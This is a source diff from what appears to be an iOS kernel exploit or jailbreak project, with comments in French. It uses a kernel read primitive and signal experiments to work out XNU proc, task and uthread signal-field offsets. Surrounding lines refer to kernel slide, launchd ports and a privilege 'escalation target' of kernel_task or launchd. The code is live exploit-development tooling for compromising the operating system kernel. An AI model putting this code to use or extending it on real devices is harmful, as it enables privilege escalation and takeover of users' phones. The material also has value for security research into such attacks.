@@ -18,6 +18,8 @@
 #import <sys/wait.h>
 #import <signal.h>
 
+static void v167NoopSignalHandler(int signo) { (void)signo; }
+
 // v130: proc_listallpids / proc_name sont declares ici plutot qu'importes.
 // `#import <libproc.h>` fait echouer ScanDependencies de main.m sur ce SDK
 // (build v130 en echec), alors que les symboles sont bien dans libSystem.
@@ -1743,6 +1745,13 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     if (ulink < 0) ulink = 0x118;
     if (ulink > 0x800) ulink = 0x800;
 
+    // v167 : 1 = experience signaux (handler + blocage + raise), 0 = temoin.
+    NSString *sigExpEnv = [NSProcessInfo.processInfo.environment
+        objectForKey:@"KRW_SIGEXP"];
+    long sigExp = sigExpEnv.length ? strtol(sigExpEnv.UTF8String, NULL, 0) : 0;
+    if (sigExp < 0) sigExp = 0;
+    if (sigExp > 1) sigExp = 1;
+
     uint64_t (^dec39)(uint64_t) = ^uint64_t(uint64_t raw) {
         uint64_t v = raw & kVA39;
         if (v & kSign39) v |= ~kVA39;
@@ -1774,7 +1783,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         uint64_t slide = info.kernelSlide;
         mach_port_t selfThreadName = mach_thread_self();
         [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC v166 slide=%#llx selfpid=%d thread_name=%u tro=%#lx "
+            @"B1b_SYNC v167 slide=%#llx selfpid=%d thread_name=%u tro=%#lx "
             @"chunk=%ld",
             slide, getpid(), (unsigned)selfThreadName, troOffset, troChunk]];
 
@@ -1850,265 +1859,92 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             goto b1b_done;
         }
 
-        // ===== S2 (v164): marche de la liste des uthread de NOTRE proc =====
+        // ===== S5 (v167): recherche de uu_siglist et uu_sigmask =====
         //
-        // Objectif : trancher trois offsets d'un seul coup.
-        //   proc_uthlist = 0x90   (fork + table A19 Cyanide)
-        //   uthread_list = 0x118  (fork + table A19 Cyanide)
-        //   thread_size  = 0x5d0 (fork)  contre  0x5e8 (table A19)
+        // v166 a montre que la fenetre uthread+0xe0..0xff ne change pas quand on
+        // bloque un signal : uu_sigmask = 0xfc (valeur du fork) est donc FAUX.
+        // On cherche ici les deux champs sur TOUT le uthread (0x200 octets).
         //
-        // v154 avait trouve un pointeur noyau a thread+0x6e8, soit exactement
-        // 0x5d0 + 0x118, mais l'invariant teste etait faux pour un maillon qui
-        // n'est pas a l'offset 0 de l'element : il fallait tester
-        //   tqe_prev(premier)   == &head.tqh_first   (proc + uhead)
-        //   tqe_prev(suivant)   == lien du precedent  (precedent + ulink)
+        // KRW_SIGEXP=1 : handler SIGUSR2 installe par l'API normale, puis on
+        // bloque tous les signaux sauf les fatals, puis on leve SIGUSR2.  Le
+        // signal reste en attente, donc
+        //   uu_sigmask = un grand masque reconnaissable (>= 0xffff0000)
+        //   uu_siglist = 0x40000000 (bit 30 = signal 31 = SIGUSR2)
+        // KRW_SIGEXP=0 (defaut) : balayage temoin, sans rien changer.
         //
-        // GARDE : on ne marche QUE tant que l'invariant tient.  Au premier
-        // echec on s'arrete net -- c'est exactement la regle qui a manque en
-        // v152 (lecture a premier + 0x450 sur une tete non verifiee).
+        // Aucune ecriture noyau : tout passe par les appels systeme normaux, et
+        // tout est restaure a la fin.
         {
-            uint64_t headAddr = p + (uint64_t)uhead;
-            uint64_t rawFirst = 0;
-            if (!safe(headAddr) ||
-                krw_kreadbuf(headAddr, &rawFirst, sizeof(rawFirst)) !=
-                    KRWStatusOK) {
+            void (*oldH)(int) = SIG_DFL;
+            sigset_t blockSet, oldSet;
+            int maskOk = 0;
+            if (sigExp) {
+                oldH = signal(SIGUSR2, v167NoopSignalHandler);
+                sigfillset(&blockSet);
+                int keep[] = {SIGILL, SIGTRAP, SIGABRT, SIGBUS, SIGFPE,
+                              SIGKILL, SIGSEGV, SIGSYS, SIGSTOP};
+                for (unsigned i = 0; i < sizeof(keep) / sizeof(keep[0]); i++) {
+                    sigdelset(&blockSet, keep[i]);
+                }
+                maskOk = (sigprocmask(SIG_BLOCK, &blockSet, &oldSet) == 0);
+                int raised = raise(SIGUSR2);
                 [self writeRunLog:[NSString stringWithFormat:
-                    @"S2 ABORT proc+%#lx illisible", uhead]];
-                goto b1b_done;
-            }
-            b1bOps++;
-            uint64_t cur = dec39(rawFirst);
-            [self writeRunLog:[NSString stringWithFormat:
-                @"S2 head=%#llx first_raw=%#llx first=%#llx canon=%d ops=%d",
-                headAddr, rawFirst, cur, safe(cur) ? 1 : 0, b1bOps]];
-            if (!safe(cur)) {
-                [self writeRunLog:@"S2 ABORT premier element non canonique"];
-                goto b1b_done;
+                    @"S5_SETUP exp=1 mask_ok=%d raise=%d ops=%d",
+                    maskOk ? 1 : 0, raised, b1bOps]];
+            } else {
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S5_SETUP exp=0 (temoin) ops=%d", b1bOps]];
             }
 
-            uint64_t expectedPrev = headAddr;
-            int foundDelta = -1;
-            for (int i = 0; i < 20 && b1bOps < B1B_BUDGET - 2; i++) {
-                uint64_t linkAddr = cur + (uint64_t)ulink;
-                if (!safe(linkAddr)) {
-                    [self writeRunLog:[NSString stringWithFormat:
-                        @"S2_STOP i=%d lien non canonique cur=%#llx", i, cur]];
-                    break;
-                }
-                uint64_t pair[2] = {0, 0};
-                if (krw_kreadbuf(linkAddr, pair, sizeof(pair)) !=
-                    KRWStatusOK) {
+            uint64_t myUthread = thread + 0x5d0;
+            int nMatch = 0;
+            for (int k = 0; k < 32 && b1bOps < B1B_BUDGET - 2; k++) {
+                uint64_t addr = myUthread + (uint64_t)k * 16;
+                if (!safe(addr)) continue;
+                uint8_t buf[16] = {0};
+                if (krw_kreadbuf(addr, buf, sizeof(buf)) != KRWStatusOK) {
                     b1bOps++;
-                    [self writeRunLog:[NSString stringWithFormat:
-                        @"S2_STOP i=%d lecture du lien echouee cur=%#llx "
-                        @"ops=%d", i, cur, b1bOps]];
-                    break;
+                    continue;
                 }
                 b1bOps++;
-                uint64_t next = dec39(pair[0]);
-                uint64_t prev = dec39(pair[1]);
-                long long delta = (long long)(cur - thread);
-                BOOL invOK = (prev == expectedPrev);
-                [self writeRunLog:[NSString stringWithFormat:
-                    @"S2_W i=%d cur=%#llx delta=%lld next=%#llx prev=%#llx "
-                    @"attendu=%#llx inv=%d ops=%d",
-                    i, cur, delta, next, prev, expectedPrev,
-                    invOK ? 1 : 0, b1bOps]];
-
-                if (delta >= 0 && delta < 0x1000) {
-                    foundDelta = (int)delta;
+                uint32_t w[4] = {0, 0, 0, 0};
+                for (int j = 0; j < 4; j++) memcpy(&w[j], buf + j * 4, 4);
+                for (int j = 0; j < 4; j++) {
+                    uint32_t off = (uint32_t)(k * 16 + j * 4);
                     [self writeRunLog:[NSString stringWithFormat:
-                        @"S2_FOUND thread_size=%#x (element - thread)",
-                        foundDelta]];
-                    // uu_siglist (0xf4) et uu_sigmask (0xfc) tombent dans la
-                    // meme fenetre de 16 octets a partir de 0xf0.
-                    uint8_t sigbuf[16] = {0};
-                    if (safe(cur + 0xf0) &&
-                        krw_kreadbuf(cur + 0xf0, sigbuf, sizeof(sigbuf)) ==
-                            KRWStatusOK) {
-                        b1bOps++;
-                        uint32_t siglist = 0, sigmask = 0;
-                        memcpy(&siglist, sigbuf + 4, sizeof(siglist));
-                        memcpy(&sigmask, sigbuf + 12, sizeof(sigmask));
+                        @"S5_W uthread+%#x=%#x", off, w[j]]];
+                    if (w[j] == 0x40000000U) {
+                        nMatch++;
                         [self writeRunLog:[NSString stringWithFormat:
-                            @"S2_SIG uthread+0xf4 siglist=%#x sigmask=%#x "
-                            @"ops=%d", siglist, sigmask, b1bOps]];
+                            @"S5_MATCH_SIGLIST uthread+%#x=%#x", off, w[j]]];
+                    } else if (w[j] >= 0xFFFF0000U) {
+                        nMatch++;
+                        [self writeRunLog:[NSString stringWithFormat:
+                            @"S5_MATCH_SIGMASK uthread+%#x=%#x", off, w[j]]];
                     }
                 }
-
-                if (!invOK) {
-                    [self writeRunLog:[NSString stringWithFormat:
-                        @"S2_STOP i=%d invariant rompu -- arret", i]];
-                    break;
-                }
-                if (!next) {
-                    [self writeRunLog:[NSString stringWithFormat:
-                        @"S2_END i=%d dernier element (next=0)", i]];
-                    break;
-                }
-                if (next == cur ||
-                    (next > cur ? next - cur : cur - next) > 0x4000000ULL) {
-                    [self writeRunLog:[NSString stringWithFormat:
-                        @"S2_STOP i=%d next hors zone next=%#llx", i, next]];
-                    break;
-                }
-                expectedPrev = linkAddr;
-                cur = next;
-            }
-            [self writeRunLog:[NSString stringWithFormat:
-                @"S2_RESULT head=%#lx link=%#lx foundDelta=%d ops=%d budget=%d",
-                uhead, ulink, foundDelta, b1bOps, B1B_BUDGET]];
-        }
-        // ===== S3 (v165): champs signaux du proc, de la tache et du uthread =====
-        //
-        // LECTURE SEULE, et uniquement a des adresses d'objets deja verifies :
-        // notre proc, notre tache (incluse a p+0x768), notre thread.  Aucun
-        // pointeur lu n'est dereference -- c'est la regle qui a manque en v152.
-        //
-        // Ce que ca tranche :
-        //   p_sigacts   +0x190  pointeur ou structure incluse ?
-        //   p_sigmask / p_sigignore / p_sigcatch  +0x548 / +0x54c / +0x550
-        //   task_shared_region_slide  task + 0x644
-        //   uthread     fenetre +0xe0..+0xff (siglist 0xf4, sigmask 0xfc ?)
-        {
-            uint64_t sigactsRaw = 0;
-            if (safe(p + 0x190) &&
-                krw_kreadbuf(p + 0x190, &sigactsRaw, sizeof(sigactsRaw)) ==
-                    KRWStatusOK) {
-                b1bOps++;
-                uint64_t sa = dec39(sigactsRaw);
-                [self writeRunLog:[NSString stringWithFormat:
-                    @"S3_SIGACTS proc+0x190 raw=%#llx dec=%#llx canon=%d "
-                    @"ops=%d", sigactsRaw, sa, safe(sa) ? 1 : 0, b1bOps]];
             }
 
-            uint8_t pm[16] = {0};
-            if (safe(p + 0x540) &&
-                krw_kreadbuf(p + 0x540, pm, sizeof(pm)) == KRWStatusOK) {
-                b1bOps++;
-                uint32_t v540 = 0, v544 = 0, v548 = 0, v54c = 0;
-                memcpy(&v540, pm + 0, sizeof(v540));
-                memcpy(&v544, pm + 4, sizeof(v544));
-                memcpy(&v548, pm + 8, sizeof(v548));
-                memcpy(&v54c, pm + 12, sizeof(v54c));
+            if (sigExp) {
+                // On debloque : le signal en attente est livre au handler, donc
+                // uu_siglist retombe a 0 alors que uu_sigmask reste en place.
+                if (maskOk) sigprocmask(SIG_SETMASK, &oldSet, NULL);
+                signal(SIGUSR2, oldH ? oldH : SIG_DFL);
                 [self writeRunLog:[NSString stringWithFormat:
-                    @"S3_PROCSIG +0x540=%#x +0x544=%#x +0x548=%#x +0x54c=%#x "
-                    @"ops=%d", v540, v544, v548, v54c, b1bOps]];
-            }
-            uint32_t v550 = 0;
-            if (safe(p + 0x550) &&
-                krw_kreadbuf(p + 0x550, &v550, sizeof(v550)) == KRWStatusOK) {
-                b1bOps++;
+                    @"S5_RESTORE nMatch=%d ops=%d budget=%d",
+                    nMatch, b1bOps, B1B_BUDGET]];
+            } else {
                 [self writeRunLog:[NSString stringWithFormat:
-                    @"S3_PROCSIG +0x550=%#x ops=%d", v550, b1bOps]];
+                    @"S5_RESULT temoin nMatch=%d ops=%d budget=%d",
+                    nMatch, b1bOps, B1B_BUDGET]];
             }
-
-            uint32_t slide32 = 0;
-            if (safe(task + 0x644) &&
-                krw_kreadbuf(task + 0x644, &slide32, sizeof(slide32)) ==
-                    KRWStatusOK) {
-                b1bOps++;
-                [self writeRunLog:[NSString stringWithFormat:
-                    @"S3_TASKSLIDE task+0x644=%#x ops=%d", slide32, b1bOps]];
-            }
-
-            uint8_t uw[32] = {0};
-            uint64_t myUthread = thread + 0x5d0;
-            if (safe(myUthread + 0xe0) &&
-                krw_kreadbuf(myUthread + 0xe0, uw, sizeof(uw)) == KRWStatusOK) {
-                b1bOps++;
-                uint32_t w[8] = {0};
-                for (int k = 0; k < 8; k++) memcpy(&w[k], uw + k * 4, 4);
-                [self writeRunLog:[NSString stringWithFormat:
-                    @"S3_UTHREAD +0xe0=%#x +0xe4=%#x +0xe8=%#x +0xec=%#x "
-                    @"+0xf0=%#x +0xf4=%#x +0xf8=%#x +0xfc=%#x ops=%d",
-                    w[0], w[1], w[2], w[3], w[4], w[5], w[6], w[7], b1bOps]];
-            }
-            [self writeRunLog:[NSString stringWithFormat:
-                @"S3_RESULT ops=%d budget=%d", b1bOps, B1B_BUDGET]];
-        }
-        // ===== S4 (v166): EXPERIENCE DISCRIMINANTE SUR LES CHAMPS SIGNAUX =====
-        //
-        // Aucune ecriture dans le noyau : tout passe par les appels systeme
-        // normaux, puis on relit.  Le champ qui change est le bon.
-        //
-        //   signal(SIGUSR1, SIG_IGN)          -> p_sigignore  bit 30 (0x40000000)
-        //                                        et ps_sigact[30] = 1 (SIG_IGN)
-        //                                        a proc + 0x190 + 30*8 = proc + 0x280
-        //   sigprocmask(SIG_BLOCK,{SIGUSR2})  -> uu_sigmask    bit 31 (0x80000000)
-        //                                        quelque part dans uthread+0xe0..0xff
-        //
-        // v165 a mesure p_sigignore = 0x18488000 et uu_sigmask(0xfc) = 0xfbfee027
-        // -- cette valeur etant identique sur deux threads et deux runs, elle ne
-        // peut pas etre un masque de signaux.  On tranche ici.
-        //
-        // Restauration complete a la fin (SIG_DFL + ancien masque).
-        {
-            void (*oldIgn)(int) = signal(SIGUSR1, SIG_IGN);
-            sigset_t blockSet, oldSet;
-            sigemptyset(&blockSet);
-            sigaddset(&blockSet, SIGUSR2);
-            int maskOk = (sigprocmask(SIG_BLOCK, &blockSet, &oldSet) == 0);
-
-            [self writeRunLog:[NSString stringWithFormat:
-                @"S4_SETUP sigusr1=SIG_IGN ancien=%#llx mask_ok=%d ops=%d",
-                (unsigned long long)(uintptr_t)oldIgn, maskOk ? 1 : 0,
-                b1bOps]];
-
-            uint8_t pm[16] = {0};
-            if (safe(p + 0x540) &&
-                krw_kreadbuf(p + 0x540, pm, sizeof(pm)) == KRWStatusOK) {
-                b1bOps++;
-                uint32_t v540 = 0, v544 = 0, v548 = 0, v54c = 0;
-                memcpy(&v540, pm + 0, sizeof(v540));
-                memcpy(&v544, pm + 4, sizeof(v544));
-                memcpy(&v548, pm + 8, sizeof(v548));
-                memcpy(&v54c, pm + 12, sizeof(v54c));
-                [self writeRunLog:[NSString stringWithFormat:
-                    @"S4_PROCSIG +0x540=%#x +0x544=%#x +0x548=%#x +0x54c=%#x "
-                    @"ops=%d", v540, v544, v548, v54c, b1bOps]];
-            }
-            uint32_t v550 = 0;
-            if (safe(p + 0x550) &&
-                krw_kreadbuf(p + 0x550, &v550, sizeof(v550)) == KRWStatusOK) {
-                b1bOps++;
-                [self writeRunLog:[NSString stringWithFormat:
-                    @"S4_PROCSIG +0x550=%#x ops=%d", v550, b1bOps]];
-            }
-
-            uint64_t act30 = 0;
-            if (safe(p + 0x280) &&
-                krw_kreadbuf(p + 0x280, &act30, sizeof(act30)) == KRWStatusOK) {
-                b1bOps++;
-                [self writeRunLog:[NSString stringWithFormat:
-                    @"S4_ACT30 proc+0x280=%#llx (1 = SIG_IGN si sigacts est "
-                    @"inclus a 0x190) ops=%d", act30, b1bOps]];
-            }
-
-            uint8_t uw[32] = {0};
-            uint64_t myUthread = thread + 0x5d0;
-            if (safe(myUthread + 0xe0) &&
-                krw_kreadbuf(myUthread + 0xe0, uw, sizeof(uw)) == KRWStatusOK) {
-                b1bOps++;
-                uint32_t w[8] = {0};
-                for (int k = 0; k < 8; k++) memcpy(&w[k], uw + k * 4, 4);
-                [self writeRunLog:[NSString stringWithFormat:
-                    @"S4_UTHREAD +0xe0=%#x +0xe4=%#x +0xe8=%#x +0xec=%#x "
-                    @"+0xf0=%#x +0xf4=%#x +0xf8=%#x +0xfc=%#x ops=%d",
-                    w[0], w[1], w[2], w[3], w[4], w[5], w[6], w[7], b1bOps]];
-            }
-
-            signal(SIGUSR1, oldIgn ? oldIgn : SIG_DFL);
-            if (maskOk) sigprocmask(SIG_SETMASK, &oldSet, NULL);
-            [self writeRunLog:[NSString stringWithFormat:
-                @"S4_RESTORE ops=%d budget=%d", b1bOps, B1B_BUDGET]];
         }
     b1b_done:;
     } else {
         [self writeRunLog:@"B1b_SYNC SKIP no proc/ucred or no f2b"];
     }
     [self append:[NSString stringWithFormat:
-        @"B1b v166: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
+        @"B1b v167: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
         ipcSpace, ipcTable, freeIdx, launchdPort, b1bOps]];
 
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
